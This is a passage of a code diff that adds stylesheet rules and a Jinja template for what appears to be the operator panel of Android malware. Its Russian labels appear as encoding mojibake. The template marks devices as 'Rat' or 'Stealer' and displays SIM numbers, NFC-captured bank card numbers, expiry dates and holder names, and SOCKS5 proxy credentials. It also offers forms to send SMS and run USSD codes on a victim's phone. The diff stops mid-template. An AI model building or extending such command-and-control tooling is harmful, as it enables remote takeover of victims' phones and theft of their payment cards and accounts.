+  transition: all .2s ease;
+}
+.dm-back:hover {
+  background: rgba(255,255,255,.12);
+  color: #fff;
+  text-decoration: none;
+}
+
+.dm-tabs {
+  display: flex;
+  flex-wrap: wrap;
+  gap: .4rem;
+  margin-bottom: 1.25rem;
+  padding: .4rem;
+  background: rgba(255,255,255,.05);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 14px;
+}
+.dm-tab {
+  appearance: none;
+  border: 0;
+  background: transparent;
+  color: rgba(255,255,255,.65);
+  font-family: inherit;
+  font-size: .9rem;
+  font-weight: 500;
+  padding: .65rem 1rem;
+  border-radius: 10px;
+  cursor: pointer;
+  transition: all .2s ease;
+}
+.dm-tab:hover { color: #fff; background: rgba(255,255,255,.06); }
+.dm-tab.active {
+  color: #000;
+  background: #fff;
+}
+.dm-tab i { margin-right: .4rem; opacity: .85; }
+.dm-tab .cnt {
+  margin-left: .35rem;
+  font-size: .72rem;
+  opacity: .85;
+  background: rgba(0,0,0,.18);
+  padding: .1rem .35rem;
+  border-radius: 6px;
+}
+
+.dm-panel { display: none; }
+.dm-panel.active { display: block; animation: dmFade .25s ease; }
+@keyframes dmFade {
+  from { opacity: 0; transform: translateY(6px); }
+  to { opacity: 1; transform: none; }
+}
+
+.dm-grid {
+  display: grid;
+  gap: 1rem;
+  grid-template-columns: 1fr 1fr;
+}
+.dm-grid.one { grid-template-columns: minmax(0, 560px); }
+.dm-grid.full > * { grid-column: 1 / -1; }
+@media (max-width: 900px) { .dm-grid { grid-template-columns: 1fr; } }
+
+.dm-card {
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  overflow: hidden;
+}
+.dm-card-h {
+  display: flex;
+  align-items: center;
+  gap: .55rem;
+  padding: 1rem 1.2rem;
+  background: rgba(255,255,255,.04);
+  border-bottom: 1px solid rgba(255,255,255,.1);
+  color: #fff;
+  font-weight: 600;
+  font-size: 1rem;
+}
+.dm-card-h i { color: var(--accent); }
+.dm-card-b { padding: 1.2rem; }
+
+.dm-kv { display: grid; gap: 0; }
+.dm-kv-row {
+  display: flex;
+  justify-content: space-between;
+  align-items: baseline;
+  gap: .75rem;
+  padding: .55rem 0;
+  border-bottom: 1px solid rgba(255,255,255,.08);
+}
+.dm-kv-row:last-child { border-bottom: 0; }
+.dm-kv-k { color: rgba(255,255,255,.5); font-size: .88rem; }
+.dm-kv-v { color: #fff; font-size: .92rem; text-align: right; overflow-wrap: anywhere; }
+.dm-mono {
+  font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  font-size: .85rem;
+}
+.dm-mono.ip { color: var(--accent); }
+
+.dm-form { display: grid; gap: 1rem; }
+.dm-field { display: grid; gap: .4rem; }
+.dm-field label {
+  color: rgba(255,255,255,.85);
+  font-weight: 500;
+  font-size: .92rem;
+}
+.dm-input, .dm-select, .dm-area {
+  width: 100%;
+  background: rgba(255,255,255,.05);
+  border: 1px solid rgba(255,255,255,.2);
+  color: #fff;
+  border-radius: 12px;
+  padding: .85rem 1rem;
+  font-size: .95rem;
+  font-family: inherit;
+  outline: none;
+  transition: all .2s ease;
+}
+.dm-input::placeholder, .dm-area::placeholder { color: rgba(255,255,255,.4); }
+.dm-input:focus, .dm-select:focus, .dm-area:focus {
+  background: #0a0a0a;
+  border-color: #fff;
+  box-shadow: 0 0 0 1px #fff;
+}
+.dm-select option { background: #1a1c2e; color: #fff; }
+.dm-area { min-height: 120px; resize: vertical; }
+.dm-input:disabled, .dm-select:disabled, .dm-area:disabled {
+  opacity: .55;
+  cursor: not-allowed;
+}
+.dm-hint { color: rgba(255,255,255,.45); font-size: .85rem; line-height: 1.4; }
+
+.dm-actions { display: flex; flex-wrap: wrap; gap: .65rem; }
+.dm-btn {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  gap: .45rem;
+  min-height: 44px;
+  padding: .75rem 1.25rem;
+  border-radius: 12px;
+  border: 1px solid transparent;
+  font-family: inherit;
+  font-size: .92rem;
+  font-weight: 500;
+  cursor: pointer;
+  text-decoration: none;
+  color: #fff;
+  transition: all .2s ease;
+}
+.dm-btn:hover { color: #fff; text-decoration: none; }
+.dm-btn:disabled { opacity: .45; cursor: not-allowed; }
+.dm-btn-primary {
+  background: #fff;
+  color: #000;
+}
+.dm-btn-primary:hover { background: #e5e5e5; color: #000; }
+.dm-btn-ghost {
+  background: rgba(255,255,255,.08);
+  border-color: rgba(255,255,255,.18);
+}
+.dm-btn-ghost:hover { background: rgba(255,255,255,.14); }
+.dm-btn-block { width: 100%; }
+
+.dm-alert {
+  border-radius: 12px;
+  padding: .85rem 1rem;
+  font-size: .88rem;
+  margin-top: .25rem;
+  background: rgba(255,107,107,.12);
+  border: 1px solid rgba(255,107,107,.3);
+  color: #ffb4b4;
+}
+.dm-alert.ok {
+  background: rgba(0,184,148,.12);
+  border-color: rgba(0,184,148,.3);
+  color: #7ee0cb;
+}
+.dm-quiet { color: rgba(255,255,255,.45); font-size: .88rem; margin: 0; }
+.dm-link-row { display: grid; gap: .6rem; }
+
+.lk-empty {
+  text-align: center;
+  color: rgba(255,255,255,.45);
+  padding: 1.75rem 1rem;
+}
+.lk-hero {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 1.25rem;
+  align-items: center;
+  padding: 1rem;
+  background: rgba(255,255,255,.04);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 12px;
+  margin-bottom: 1rem;
+}
+.lk-meta {
+  font-size: .75rem;
+  text-transform: uppercase;
+  letter-spacing: .06em;
+  color: rgba(255,255,255,.5);
+  margin-bottom: .35rem;
+}
+.lk-val {
+  font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  font-size: 1.45rem;
+  font-weight: 600;
+  letter-spacing: .1em;
+  color: #fff;
+  word-break: break-all;
+}
+.lk-canvas {
+  width: 168px;
+  height: 168px;
+  display: none;
+  background: rgba(0,0,0,.35);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 12px;
+}
+.lk-list { max-height: 320px; overflow: auto; }
+.lk-item {
+  display: flex;
+  align-items: center;
+  gap: .75rem;
+  padding: .65rem .5rem;
+  border-bottom: 1px solid rgba(255,255,255,.08);
+  font-size: .88rem;
+  cursor: pointer;
+  border-radius: 8px;
+  transition: background .15s;
+}
+.lk-item:hover { background: rgba(255,255,255,.05); }
+.lk-item.active { background: #1a1a1a; }
+.lk-item:last-child { border-bottom: 0; }
+.lk-time {
+  font-family: ui-monospace, Menlo, Consolas, monospace;
+  font-size: .78rem;
+  color: rgba(255,255,255,.45);
+  min-width: 4.5rem;
+}
+.lk-kind {
+  color: rgba(255,255,255,.55);
+  min-width: 7rem;
+  font-size: .8rem;
+  text-transform: uppercase;
+  letter-spacing: .04em;
+}
+.lk-code {
+  font-family: ui-monospace, Menlo, Consolas, monospace;
+  color: #fff;
+  letter-spacing: .06em;
+}
+
+.dm-scroll { max-height: 280px; overflow: auto; display: grid; gap: .65rem; }
+.dm-note {
+  padding: .75rem;
+  background: rgba(255,255,255,.04);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 10px;
+}
+.dm-note .who { font-weight: 500; color: #fff; font-size: .9rem; }
+.dm-note .when { color: rgba(255,255,255,.4); font-size: .75rem; margin-left: .4rem; }
+.dm-note .body { color: rgba(255,255,255,.65); font-size: .86rem; margin-top: .35rem; }
+
+.dm-perm-cat {
+  background: rgba(255,255,255,.04);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 10px;
+  padding: .85rem;
+  margin-bottom: .65rem;
+}
+.dm-perm-cat h4 { margin: 0 0 .5rem; font-size: .95rem; font-weight: 600; color: #fff; }
+.dm-perm-row {
+  display: flex;
+  justify-content: space-between;
+  padding: .3rem 0;
+  border-bottom: 1px solid rgba(255,255,255,.06);
+  font-size: .86rem;
+}
+.dm-perm-row:last-child { border-bottom: 0; }
+
+/* Permissions modal â€” compact list */
+.dm-perm-modal { width: min(420px, 94vw); }
+.dm-perm-list { display: flex; flex-direction: column; gap: .55rem; }
+.dm-perm-group {
+  border: 1px solid rgba(255,255,255,.08);
+  border-radius: 12px;
+  overflow: hidden;
+  background: rgba(255,255,255,.03);
+}
+.dm-perm-group-h {
+  padding: .55rem .85rem;
+  font-size: .72rem;
+  font-weight: 600;
+  letter-spacing: .06em;
+  text-transform: uppercase;
+  color: rgba(255,255,255,.42);
+  border-bottom: 1px solid rgba(255,255,255,.06);
+}
+.dm-perm-item {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: .75rem;
+  padding: .7rem .85rem;
+  border-bottom: 1px solid rgba(255,255,255,.05);
+}
+.dm-perm-item:last-child { border-bottom: 0; }
+.dm-perm-item span:first-child {
+  font-size: .9rem;
+  color: rgba(255,255,255,.88);
+  font-weight: 450;
+}
+.dm-perm-dot {
+  width: 8px;
+  height: 8px;
+  border-radius: 50%;
+  flex-shrink: 0;
+}
+.dm-perm-dot.on { background: #3dd68c; box-shadow: 0 0 0 3px rgba(61,214,140,.15); }
+.dm-perm-dot.off { background: rgba(255,255,255,.22); }
+.dm-perm-empty {
+  text-align: center;
+  padding: 1.5rem .5rem;
+  color: rgba(255,255,255,.45);
+  font-size: .9rem;
+}
+.dm-perm-err {
+  text-align: center;
+  padding: 1.25rem .75rem;
+  color: #ff8e8e;
+  font-size: .9rem;
+}
+.dm-tile-grid {
+  display: flex;
+  flex-direction: column;
+  gap: .7rem;
+}
+.dm-tile {
+  display: grid;
+  grid-template-columns: 2.75rem 1fr auto;
+  align-items: center;
+  gap: 1rem 1.15rem;
+  min-height: 0;
+  padding: 1.05rem 1.2rem;
+  border-radius: 10px;
+  border: 1px solid rgba(255,255,255,.1);
+  background: rgba(255,255,255,.035);
+  color: #fff;
+  text-decoration: none;
+  cursor: pointer;
+  transition: background .15s ease, border-color .15s ease;
+  font-family: inherit;
+  text-align: left;
+  width: 100%;
+}
+.dm-tile:hover {
+  background: rgba(255,255,255,.06);
+  border-color: rgba(255,255,255,.18);
+  color: #fff;
+  text-decoration: none;
+  transform: none;
+}
+.dm-tile:disabled,
+.dm-tile[disabled] {
+  opacity: .45;
+  pointer-events: none;
+}
+.dm-tile i {
+  width: 2.5rem;
+  height: 2.5rem;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  border-radius: 8px;
+  background: rgba(255,255,255,.06);
+  color: rgba(255,255,255,.75);
+  font-size: .95rem;
+}
+.dm-tile .dm-tile-text {
+  display: flex;
+  flex-direction: column;
+  gap: .2rem;
+  min-width: 0;
+}
+.dm-tile strong {
+  font-size: .95rem;
+  font-weight: 600;
+  color: #fff;
+}
+.dm-tile span {
+  font-size: .8rem;
+  color: rgba(255,255,255,.48);
+  line-height: 1.35;
+}
+.dm-tile .dm-tile-go {
+  color: rgba(255,255,255,.35);
+  font-size: .85rem;
+}
+.dm-modal-bg {
+  position: fixed;
+  inset: 0;
+  z-index: 8000;
+  background: rgba(6, 6, 10, .55);
+  -webkit-backdrop-filter: blur(10px) saturate(140%);
+  backdrop-filter: blur(10px) saturate(140%);
+  display: none;
+  align-items: center;
+  justify-content: center;
+  padding: 1.25rem;
+}
+.dm-modal-bg.show { display: flex; }
+.dm-modal {
+  width: min(720px, 100%);
+  max-height: min(80vh, 720px);
+  background: var(--surface-strong, rgba(18, 18, 26, 0.72));
+  border: 1px solid var(--border, rgba(255,255,255,.12));
+  border-radius: var(--radius, 16px);
+  box-shadow: var(--glass-shadow, 0 18px 50px rgba(0,0,0,.45), inset 0 1px 0 rgba(255,255,255,.2));
+  -webkit-backdrop-filter: blur(var(--blur, 24px)) saturate(160%);
+  backdrop-filter: blur(var(--blur, 24px)) saturate(160%);
+  display: flex;
+  flex-direction: column;
+  overflow: hidden;
+}
+.dm-modal-h {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: 1rem;
+  padding: 1rem 1.15rem;
+  border-bottom: 1px solid rgba(255,255,255,.08);
+  background: rgba(255,255,255,.03);
+}
+.dm-modal-h strong { font-size: 1rem; color: #fff; }
+.dm-modal-x {
+  background: rgba(255,255,255,.06);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 10px;
+  color: rgba(255,255,255,.65);
+  font-size: 1.15rem;
+  cursor: pointer;
+  line-height: 1;
+  padding: .35rem .55rem;
+}
+.dm-modal-x:hover { color: #fff; background: rgba(255,255,255,.1); }
+.dm-modal-b {
+  padding: 1rem 1.15rem;
+  overflow: auto;
+  flex: 1;
+}
+.dm-modal-b .dm-data-box {
+  margin-top: 0;
+  display: block;
+  border: 0;
+  background: transparent;
+  border-radius: 0;
+}
+.dm-modal-b .dm-data-table-wrap { max-height: min(55vh, 480px); }
+.dm-acc-list {
+  display: flex;
+  flex-direction: column;
+  gap: .55rem;
+}
+.dm-acc-row {
+  display: grid;
+  grid-template-columns: minmax(7.5rem, .9fr) minmax(0, 1.4fr);
+  gap: .65rem 1rem;
+  align-items: center;
+  padding: .72rem .9rem;
+  border-radius: 12px;
+  background: rgba(255,255,255,.045);
+  border: 1px solid rgba(255,255,255,.1);
+  box-shadow: inset 0 1px 0 rgba(255,255,255,.08);
+  -webkit-backdrop-filter: blur(12px) saturate(150%);
+  backdrop-filter: blur(12px) saturate(150%);
+}
+.dm-acc-type {
+  font-size: .72rem;
+  font-weight: 600;
+  letter-spacing: .03em;
+  text-transform: uppercase;
+  color: rgba(255,255,255,.55);
+  word-break: break-all;
+}
+.dm-acc-name {
+  font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  font-size: .86rem;
+  color: rgba(255,255,255,.92);
+  word-break: break-word;
+}
+.dm-acc-empty {
+  text-align: center;
+  padding: 2rem 1rem;
+  color: rgba(255,255,255,.45);
+  font-size: .9rem;
+}
+@media (max-width: 560px) {
+  .dm-acc-row { grid-template-columns: 1fr; gap: .35rem; }
+}
+.dm-ov {
+  display: grid;
+  grid-template-columns: repeat(2, minmax(0, 1fr));
+  gap: .85rem;
+}
+@media (max-width: 820px) {
+  .dm-ov { grid-template-columns: 1fr; }
+}
+.dm-ov-card {
+  background: rgba(255,255,255,.04);
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 14px;
+  padding: 1.05rem 1.15rem;
+}
+.dm-ov-card h3 {
+  margin: 0 0 .85rem;
+  font-size: .78rem;
+  font-weight: 600;
+  letter-spacing: .06em;
+  text-transform: uppercase;
+  color: rgba(255,255,255,.45);
+}
+.dm-ov-row {
+  display: grid;
+  grid-template-columns: 7.5rem 1fr;
+  gap: .55rem 1rem;
+  align-items: baseline;
+  padding: .42rem 0;
+  border-bottom: 1px solid rgba(255,255,255,.06);
+  font-size: .9rem;
+}
+.dm-ov-row:last-child { border-bottom: 0; }
+.dm-ov-k { color: rgba(255,255,255,.48); }
+.dm-ov-v { color: #fff; word-break: break-word; }
+.dm-ov-v.mono {
+  font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  font-size: .82rem;
+  color: rgba(255,255,255,.88);
+}
+.dm-pill {
+  display: inline-flex;
+  align-items: center;
+  gap: .35rem;
+  padding: .15rem .5rem;
+  border-radius: 999px;
+  font-size: .78rem;
+  font-weight: 520;
+  border: 1px solid rgba(255,255,255,.12);
+  background: rgba(255,255,255,.06);
+}
+.dm-pill.ok { color: #6ee7b7; border-color: rgba(110,231,183,.3); background: rgba(16,185,129,.12); }
+.dm-pill.bad { color: #fca5a5; border-color: rgba(252,165,165,.28); background: rgba(239,68,68,.12); }
+.dm-pill.muted { color: rgba(255,255,255,.6); }
+.dm-data-box {
+  margin-top: 1rem;
+  display: none;
+  border: 1px solid rgba(255,255,255,.1);
+  border-radius: 12px;
+  background: rgba(0,0,0,.18);
+  overflow: hidden;
+}
+.dm-data-box.show { display: block; }
+.dm-data-head {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: .75rem;
+  flex-wrap: wrap;
+  padding: .7rem .9rem;
+  border-bottom: 1px solid rgba(255,255,255,.08);
+}
+.dm-data-head strong { color: #fff; font-size: .9rem; }
+.dm-data-head .dm-hint { margin: 0; }
+.dm-data-table-wrap { max-height: 320px; overflow: auto; }
+.dm-data-table {
+  width: 100%;
+  border-collapse: collapse;
+  font-size: .82rem;
+}
+.dm-data-table th, .dm-data-table td {
+  text-align: left;
+  padding: .45rem .75rem;
+  border-bottom: 1px solid rgba(255,255,255,.06);
+  color: rgba(255,255,255,.85);
+  vertical-align: top;
+}
+.dm-data-table th {
+  position: sticky;
+  top: 0;
+  background: rgba(255,255,255,.06);
+  -webkit-backdrop-filter: blur(14px);
+  backdrop-filter: blur(14px);
+  color: rgba(255,255,255,.55);
+  font-weight: 600;
+  font-size: .74rem;
+  text-transform: uppercase;
+  letter-spacing: .04em;
+}
+.dm-btn-sm {
+  display: inline-flex;
+  align-items: center;
+  gap: .35rem;
+  padding: .35rem .7rem;
+  border-radius: 10px;
+  border: 1px solid rgba(255,255,255,.14);
+  background: rgba(255,255,255,.06);
+  color: #ededed;
+  font-size: .8rem;
+  text-decoration: none;
+  cursor: pointer;
+  box-shadow: inset 0 1px 0 rgba(255,255,255,.1);
+}
+.dm-btn-sm:hover { background: rgba(255,255,255,.1); color: #fff; text-decoration: none; }
+.dm-btn-sm[disabled] { opacity: .5; pointer-events: none; }
+</style>
+{% endblock %}
+
+{% block content %}
+{% set unlock_list = unlocks|default([]) %}
+<div class="container">
+<div class="dm">
+  <div class="dm-header">
+    <div>
+      <h1><i class="fas fa-mobile-alt"></i> Ð£Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ðµ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾Ð¼</h1>
+      <div class="dm-sub">
+        <span class="dm-id">{{ device.id|e }}</span>
+        <span>{{ device.model|e }} Â· Android {{ device.android_version|e }} Â· app {{ device.version|e }}</span>
+        <span class="dm-badge{% if not device_online|default(false) %} warn{% endif %}">
+          <span class="dot"></span>
+          {% if device_online|default(false) %}Online{% else %}Offline{% endif %}
+        </span>
+        {% if device_online|default(false) and not has_control %}
+        <span class="dm-badge warn"><span class="dot"></span>ÐÐµÑ‚ ÑƒÐ¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ñ</span>
+        {% endif %}
+      </div>
+    </div>
+    <a class="dm-back" href="{{ url_for('logs') }}"><i class="fas fa-arrow-left"></i> ÐÐ°Ð·Ð°Ð´</a>
+  </div>
+
+  <nav class="dm-tabs" role="tablist">
+    <button type="button" class="dm-tab active" data-tab="overview"><i class="fas fa-desktop"></i> ÐžÐ±Ð·Ð¾Ñ€</button>
+    <button type="button" class="dm-tab" data-tab="comms"><i class="fas fa-comments"></i> Ð¡Ð²ÑÐ·ÑŒ</button>
+    <button type="button" class="dm-tab" data-tab="tools"><i class="fas fa-tools"></i> Ð˜Ð½ÑÑ‚Ñ€ÑƒÐ¼ÐµÐ½Ñ‚Ñ‹</button>
+    {% if show_unlock|default(true) %}
+    <button type="button" class="dm-tab" data-tab="unlock"><i class="fas fa-unlock-alt"></i> Ð Ð°Ð·Ð±Ð»Ð¾ÐºÐ¸Ñ€Ð¾Ð²ÐºÐ°{% if unlock_list %}<span class="cnt">{{ unlock_list|length }}</span>{% endif %}</button>
+    {% endif %}
+    <button type="button" class="dm-tab" data-tab="comments"><i class="fas fa-comment-alt"></i> ÐšÐ¾Ð¼Ð¼ÐµÐ½Ñ‚Ð°Ñ€Ð¸Ð¸{% if log_comments %}<span class="cnt">{{ log_comments|length }}</span>{% endif %}</button>
+  </nav>
+
+  <section class="dm-panel active" id="tab-overview">
+    <div class="dm-ov">
+      <div class="dm-ov-card">
+        <h3>Ð£ÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾</h3>
+        <div class="dm-ov-row"><span class="dm-ov-k">ID</span><span class="dm-ov-v mono">{{ device.id|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">ÐœÐ¾Ð´ÐµÐ»ÑŒ</span><span class="dm-ov-v">{{ device.model|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">Android</span><span class="dm-ov-v">{{ device.android_version|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">App</span><span class="dm-ov-v">{{ device.version|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">IP</span><span class="dm-ov-v mono">{{ device.ip|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">Worker</span><span class="dm-ov-v">{{ device.worker|default('â€”')|e }}</span></div>
+      </div>
+
+      <div class="dm-ov-card">
+        <h3>Ð¡Ñ‚Ð°Ñ‚ÑƒÑ</h3>
+        <div class="dm-ov-row">
+          <span class="dm-ov-k">Ð¢Ð¸Ð¿</span>
+          <span class="dm-ov-v">
+            {% if device.app_type == 'R' %}<span class="dm-pill ok">Rat</span>
+            {% elif device.app_type == 'S' %}<span class="dm-pill muted">Stealer</span>
+            {% else %}<span class="dm-pill muted">â€”</span>{% endif %}
+          </span>
+        </div>
+        <div class="dm-ov-row">
+          <span class="dm-ov-k">HTTP</span>
+          <span class="dm-ov-v"><span class="dm-pill {% if device_online|default(false) %}ok{% else %}bad{% endif %}">{% if device_online|default(false) %}Ð¾Ð½Ð»Ð°Ð¹Ð½{% else %}Ð¾Ñ„Ñ„Ð»Ð°Ð¹Ð½{% endif %}</span></span>
+        </div>
+        {% if device.app_type == 'R' %}
+        <div class="dm-ov-row">
+          <span class="dm-ov-k">WebSocket</span>
+          <span class="dm-ov-v">
+            {% if device.ws_online is defined %}
+              <span class="dm-pill {% if device.ws_online %}ok{% else %}bad{% endif %}">{% if device.ws_online %}Ð¾Ð½Ð»Ð°Ð¹Ð½{% else %}Ð¾Ñ„Ñ„Ð»Ð°Ð¹Ð½{% endif %}</span>
+            {% else %}<span class="dm-pill muted">-</span>{% endif %}
+          </span>
+        </div>
+        <div class="dm-ov-row">
+          <span class="dm-ov-k">Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼.</span>
+          <span class="dm-ov-v">
+            {% if device.accessibility is defined %}
+              <span class="dm-pill {% if device.accessibility %}ok{% else %}bad{% endif %}">{% if device.accessibility %}Ð²ÐºÐ»{% else %}Ð²Ñ‹ÐºÐ»{% endif %}</span>
+            {% else %}<span class="dm-pill muted">Ð½ÐµÐ¸Ð·Ð²ÐµÑÑ‚Ð½Ð¾</span>{% endif %}
+          </span>
+        </div>
+        {% endif %}
+      </div>
+
+      {% if device.sim_info %}
+      <div class="dm-ov-card">
+        <h3>SIM Â· {{ device.sim_info.count|e }}</h3>
+        {% for s in device.sim_info.sims %}
+        <div class="dm-ov-row"><span class="dm-ov-k">{{ s.operator|e }}</span><span class="dm-ov-v mono">{{ s.number|e }}</span></div>
+        {% endfor %}
+      </div>
+      {% endif %}
+
+      <div class="dm-ov-card">
+        <h3>NFC ÐºÐ°Ñ€Ñ‚Ð°</h3>
+        {% set nfc = nfc_last.data if nfc_last and nfc_last.data is mapping else none %}
+        {% if nfc and (nfc.pan or nfc.uid or nfc.app) %}
+          {% if nfc.pan %}<div class="dm-ov-row"><span class="dm-ov-k">ÐšÐ°Ñ€Ñ‚Ð°</span><span class="dm-ov-v mono">{{ nfc.pan|e }}</span></div>{% endif %}
+          {% if nfc.expiry %}<div class="dm-ov-row"><span class="dm-ov-k">Ð¡Ñ€Ð¾Ðº</span><span class="dm-ov-v mono">{{ nfc.expiry|e }}</span></div>{% endif %}
+          {% if nfc.app %}<div class="dm-ov-row"><span class="dm-ov-k">ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ðµ</span><span class="dm-ov-v">{{ nfc.app|e }}</span></div>{% endif %}
+          {% if nfc.aid %}<div class="dm-ov-row"><span class="dm-ov-k">AID</span><span class="dm-ov-v mono">{{ nfc.aid|e }}</span></div>{% endif %}
+          {% if nfc.holder %}<div class="dm-ov-row"><span class="dm-ov-k">Ð˜Ð¼Ñ</span><span class="dm-ov-v">{{ nfc.holder|e }}</span></div>{% endif %}
+          {% if nfc.issuer %}<div class="dm-ov-row"><span class="dm-ov-k">Ð­Ð¼Ð¸Ñ‚ÐµÐ½Ñ‚</span><span class="dm-ov-v">{{ nfc.issuer|e }}</span></div>{% endif %}
+          {% if nfc.uid %}<div class="dm-ov-row"><span class="dm-ov-k">UID</span><span class="dm-ov-v mono">{{ nfc.uid|e }}</span></div>{% endif %}
+        {% else %}
+          <p class="dm-quiet" style="margin:0;">ÐŸÐ¾ÐºÐ° Ð½ÐµÑ‚, Ð¿Ð¾ÑÐ²Ð¸Ñ‚ÑÑ Ð¿Ð¾ÑÐ»Ðµ ÐºÐ°ÑÐ°Ð½Ð¸Ñ ÐºÐ°Ñ€Ñ‚Ñ‹</p>
+        {% endif %}
+      </div>
+
+      {% if device.px_socks_host and device.px_socks_port and device.px_socks_login and device.px_socks_password %}
+      <div class="dm-ov-card">
+        <h3>SOCKS5</h3>
+        <div class="dm-ov-row"><span class="dm-ov-k">Ð¥Ð¾ÑÑ‚</span><span class="dm-ov-v mono">{{ device.px_socks_host|e }}:{{ device.px_socks_port }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">Ð›Ð¾Ð³Ð¸Ð½</span><span class="dm-ov-v mono">{{ device.px_socks_login|e }}</span></div>
+        <div class="dm-ov-row"><span class="dm-ov-k">ÐŸÐ°Ñ€Ð¾Ð»ÑŒ</span><span class="dm-ov-v mono">{{ device.px_socks_password|e }}</span></div>
+      </div>
+      {% endif %}
+    </div>
+  </section>
+
+  <section class="dm-panel" id="tab-comms">
+    <div class="dm-grid">
+      <div class="dm-card">
+        <div class="dm-card-h"><i class="fas fa-envelope"></i> SMS</div>
+        <div class="dm-card-b">
+          <form class="dm-form" method="post" action="{{ url_for('send_sms_web') }}">
+            <input type="hidden" name="csrf_token" value="{{ csrf_token() }}"/>
+            <input type="hidden" name="device_id" value="{{ device.id }}">
+            <div class="dm-field">
+              <label for="sim_slot">Ð¡ ÐºÐ°ÐºÐ¾Ð¹ SIM</label>
+              <select class="dm-select" id="sim_slot" name="sim_slot" {% if not has_control %}disabled{% endif %}>
+                <option value="">ÐÐ²Ñ‚Ð¾</option>
+                <option value="1">SIM 1</option>
+                <option value="2">SIM 2</option>
+              </select>
+              {% if device.sim_info %}
+              <div class="dm-hint">{% for s in device.sim_info.sims %}{{ s.operator|e }}: {{ s.number|e }}{% if not loop.last %} Â· {% endif %}{% endfor %}</div>
+              {% endif %}
+            </div>
+            <div class="dm-field">
+              <label for="phone">ÐÐ¾Ð¼ÐµÑ€ Ñ‚ÐµÐ»ÐµÑ„Ð¾Ð½Ð°</label>
+              <input class="dm-input" type="text" id="phone" name="phone" placeholder="+79123456789" required {% if not has_control %}disabled{% endif %}>
+            </div>
+            <div class="dm-field">
+              <label for="text">Ð¢ÐµÐºÑÑ‚ ÑÐ¾Ð¾Ð±Ñ‰ÐµÐ½Ð¸Ñ</label>
+              <textarea class="dm-area" id="text" name="text" placeholder="Ð’Ð²ÐµÐ´Ð¸Ñ‚Ðµ Ñ‚ÐµÐºÑÑ‚ ÑÐ¾Ð¾Ð±Ñ‰ÐµÐ½Ð¸Ñ" required {% if not has_control %}disabled{% endif %}></textarea>
+            </div>
+            <div class="dm-actions">
+              <button type="submit" class="dm-btn dm-btn-primary" {% if not has_control %}disabled{% endif %}>
+                <i class="fas fa-paper-plane"></i> ÐžÑ‚Ð¿Ñ€Ð°Ð²Ð¸Ñ‚ÑŒ
+              </button>
+            </div>
+            {% if not has_control %}
+            <div class="dm-alert">
+              {% if not device_online %}
+                Ð£Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ðµ Ð½ÐµÐ´Ð¾ÑÑ‚ÑƒÐ¿Ð½Ð¾: ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾ Ð¾Ñ„Ð»Ð°Ð¹Ð½
+              {% else %}
+                Ð£Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ðµ Ð½ÐµÐ´Ð¾ÑÑ‚ÑƒÐ¿Ð½Ð¾: Ð½ÐµÐ´Ð¾ÑÑ‚Ð°Ñ‚Ð¾Ñ‡Ð½Ð¾ Ð¿Ñ€Ð°Ð²
+              {% endif %}
+            </div>
+            {% endif %}
+          </form>
+        </div>
+      </div>
+
+      <div class="dm-card">
+        <div class="dm-card-h"><i class="fas fa-phone-alt"></i> USSD</div>
+        <div class="dm-card-b">
+          <div class="dm-form">
+            <div class="dm-field">
+              <label for="ussdCode">USSD ÐºÐ¾Ð´</label>
+              <input class="dm-input" type="text" id="ussdCode" placeholder="*100#" pattern="[\*#0-9]+">
+              <div class="dm-hint">ÐŸÑ€Ð¸Ð¼ÐµÑ€Ñ‹: *100#, *102#, *105#</div>
+            </div>
+            <div class="dm-field">
+              <label for="ussdSimSlot">SIM</label>
+              <select class="dm-select" id="ussdSimSlot" {% if not has_control %}disabled{% endif %}>
+                <option value="">ÐŸÐ¾ ÑƒÐ¼Ð¾Ð»Ñ‡Ð°Ð½Ð¸ÑŽ</option>
+                <option value="0">SIM 1</option>
+                <option value="1">SIM 2</option>
+              </select>
+            </div>
+            <button type="button" id="ussdSubmitBtn" class="dm-btn dm-btn-primary" {% if not has_control %}disabled{% endif %}>
+              <i class="fas fa-phone-alt"></i> Ð’Ñ‹Ð¿Ð¾Ð»Ð½Ð¸Ñ‚ÑŒ
+            </button>
+            <div id="ussdStatus" style="display:none;"></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section class="dm-panel" id="tab-tools">
+    <div class="dm-grid" style="grid-template-columns:1fr;">
+      <div class="dm-card">
